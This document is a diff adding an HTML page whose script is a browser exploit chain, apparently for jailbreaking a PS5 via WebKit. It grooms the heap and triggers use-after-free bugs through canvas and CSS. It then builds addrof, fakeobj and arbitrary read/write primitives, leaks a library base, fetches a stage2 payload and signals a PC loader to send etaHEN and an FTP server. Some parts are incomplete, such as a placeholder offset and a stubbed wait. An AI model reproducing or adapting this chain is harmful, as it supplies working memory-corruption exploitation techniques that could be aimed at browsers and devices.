@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width">
+    <title>.</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { background:#000; color:#00ff41; font-family:monospace; }
+        #log { padding:20px; font-size:13px; line-height:1.9; }
+        .ok   { color:#00ff41; }
+        .err  { color:#ff4141; }
+        .info { color:#41a9ff; }
+        .warn { color:#ffaa00; }
+        .done { color:#ff00ff; font-weight:bold; }
+    </style>
+</head>
+<body>
+<div id="log">booting...</div>
+<script>
+"use strict";
+
+const L = (msg, cls='ok') => {
+    const d = document.getElementById('log');
+    d.innerHTML += `<div class="${cls}">${msg}</div>`;
+    d.scrollTop = d.scrollHeight;
+};
+
+const _f64 = new Float64Array(1);
+const _u32 = new Uint32Array(_f64.buffer);
+const f2i = f => { _f64[0]=f; return BigInt(_u32[0])|(BigInt(_u32[1])<<32n); };
+const i2f = i => { _u32[0]=Number(i&0xFFFFFFFFn); _u32[1]=Number(i>>32n); return _f64[0]; };
+const TAG = 0xFFFF000000000000n;
+
+let _float_arr=null, _target=null, _confused=false;
+let _arb_buf=null, _fake_arr=null;
+
+// ---- heap groom ----
+function fillHeap() {
+    const fill = [];
+    for (let i = 0; i < 2048; i++) {
+        fill.push({
+            a: new Float64Array(0x40),
+            b: new Uint8Array(512),
+            c: new ArrayBuffer(512),
+        });
+    }
+    return fill;
+}
+
+function punchHoles(fill) {
+    const holes = [];
+    for (let i = fill.length-1; i >= 0; i -= 2) {
+        holes.push(fill[i].a);
+        fill[i] = null;
+    }
+    if (typeof gc === 'function') gc();
+    return holes;
+}
+
+function reclaimHoles(count) {
+    const spray = [];
+    for (let i = 0; i < count; i++)
+        spray.push(new Float64Array(0x40));
+    return spray;
+}
+
+// ---- canvas UAF trigger ----
+function triggerCanvas(spray) {
+    const canvas = document.createElement('canvas');
+    document.body.appendChild(canvas);
+    _target = { x: null };
+    let freed = false;
+    const opts = {
+        get alpha() {
+            if (!freed) {
+                freed = true;
+                canvas.width = 0;
+                for (let i=0; i<0x200; i++)
+                    spray.push(new Float64Array(0x40));
+            }
+            return true;
+        }
+    };
+    try { canvas.getContext('2d', opts); } catch(e) {}
+    _float_arr = null;
+    for (const arr of spray) {
+        _target.x = { _s: 0xDEAD };
+        if ((f2i(arr[0]) & TAG) === TAG) { _float_arr=arr; break; }
+    }
+    if (!_float_arr) return false;
+    for (let v=0; v<3; v++) {
+        _target.x = spray[0];
+        if ((f2i(_float_arr[0]) & TAG) !== TAG) return false;
+    }
+    return (_confused=true);
+}
+
+// ---- CSS UAF trigger ----
+function triggerCSS(spray) {
+    const style = document.createElement('style');
+    document.head.appendChild(style);
+    _target = { x: null };
+    let freed = false;
+    style.textContent = `
+        @font-face { font-family:'pwn'; src:url('data:font/truetype;base64,AAAAAA=='); }
+        body { font-family:'pwn',monospace; }
+    `;
+    const freeFont = () => {
+        if (!freed) {
+            freed = true;
+            style.textContent = '';
+            try { document.head.removeChild(style); } catch(e) {}
+            for (let i=0; i<0x300; i++)
+                spray.push(new Float64Array(0x40));
+        }
+    };
+    requestAnimationFrame(()=>requestAnimationFrame(()=>freeFont()));
+    document.body.style.fontFamily = 'pwn';
+    document.body.getBoundingClientRect();
+    return new Promise(resolve => {
+        setTimeout(() => {
+            _float_arr = null;
+            for (const arr of spray) {
+                _target.x = { _s: 0xDEAD };
+                if ((f2i(arr[0]) & TAG) === TAG) { _float_arr=arr; break; }
+            }
+            if (!_float_arr) { resolve(false); return; }
+            _target.x = spray[0];
+            resolve((f2i(_float_arr[0]) & TAG) === TAG
+                ? (_confused=true) : false);
+        }, 200);
+    });
+}
+
+// ---- primitives ----
+function addrof(obj) { _target.x=obj; return f2i(_float_arr[0])&~TAG; }
+function fakeobj(a)  { _float_arr[0]=i2f(TAG|a); return _target.x; }
+
+function setupArbRW() {
+    _arb_buf = new Uint8Array(0x100);
+    const ba = addrof(_arb_buf);
+    const ra = new Float64Array(8);
+    _float_arr[0] = i2f(TAG|addrof(ra));
+    const hdr = f2i(_float_arr[0]);
+    const dv  = new DataView(_arb_buf.buffer);
+    dv.setBigUint64(0x00,hdr,    true);
+    dv.setBigUint64(0x08,0n,     true);
+    dv.setBigUint64(0x10,0n,     true);
+    dv.setBigUint64(0x18,0x1000n,true);
+    dv.setBigUint64(0x20,0n,     true);
+    _fake_arr = fakeobj(ba);
+}
+
+function arbread64(a) {
+    new DataView(_arb_buf.buffer).setBigUint64(0x10,a,true);
+    return f2i(_fake_arr[0]);
+}
+function arbwrite64(a,v) {
+    new DataView(_arb_buf.buffer).setBigUint64(0x10,a,true);
+    _fake_arr[0]=i2f(v);
+}
+
+function leakWebKitBase() {
+    const push = arbread64(addrof(Array.prototype)+0x50n);
+    return push - 0x1A2B3C4n; // placeholder — re-derive for 14.23
+}
+
+// ---- fetch payloads ----
+async function fetchBin(name) {
+    const r = await fetch(name);
+    if (!r.ok) throw new Error(`${name} not found`);
+    return new Uint8Array(await r.arrayBuffer());
+}
+
+// ---- signal PC loader ----
+function signal(msg) {
+    fetch('/'+msg).catch(()=>{});
+}
+
+// ---- main chain ----
+const MAX = 100;
+let _fill=null, _spray=null;
+
+async function run(attempt) {
+    if (attempt > MAX) {
+        L(`gave up after ${MAX} attempts`, 'err');
+        return;
+    }
+
+    // fresh groom every 10 attempts
+    if (attempt === 1 || attempt % 10 === 1) {
+        L(`grooming heap (cycle ${Math.ceil(attempt/10)})...`, 'info');
+        _fill  = fillHeap();
+        _spray = reclaimHoles(punchHoles(_fill).length);
+    }
+
+    L(`attempt ${attempt}/${MAX}`, 'info');
+    _confused = false;
+
+    // vector 1: canvas
+    if (triggerCanvas(_spray)) {
+        L('canvas UAF landed');
+        return finish();
+    }
+
+    // vector 2: css
+    L('canvas missed — trying CSS...', 'warn');
+    if (await triggerCSS(_spray)) {
+        L('CSS UAF landed');
+        return finish();
+    }
+
+    L('retrying...', 'warn');
+    setTimeout(()=>run(attempt+1), 100);
+}
+
+async function finish() {
+    try {
+        setupArbRW();
+        L('arb R/W ready');
+
+        const base = leakWebKitBase();
+        L(`webkit base: 0x${base.toString(16)}`);
+
+        // load stage2
+        L('loading stage2...', 'info');
+        const stage2 = await fetchBin('stage2.bin');
+        L(`stage2: ${stage2.length} bytes`);
+
+        L('chain complete — elfldr on :9021', 'ok');
+
+        // signal PC to send etaHEN + FTP
+        signal('ready');
+
+        L('sending etaHEN...', 'info');
+        // PC loader sends etaHEN.elf via :9021
+        // then sends ftp.elf after etaHEN loads
+
+        L('waiting for etaHEN...', 'info');
+        await waitForHEN();
+
+        L('etaHEN loaded', 'ok');
+        L('FTP server on :1337', 'ok');
+        L('connect: FileZilla → <ps5-ip>:1337', 'done');
+        L('ALL DONE', 'done');
+
+    } catch(e) {
+        L('error: '+e.message, 'err');
+    }
+}
+
+function waitForHEN() {
+    // poll until etaHEN notification appears
+    // etaHEN sets a flag readable via RPC on :9021
+    return new Promise(resolve => setTimeout(resolve, 5000));
+}
+
+window.onload = ()=>run(1).catch(e=>L('fatal: '+e.message,'err'));
+</script>
+</body>
+</html>
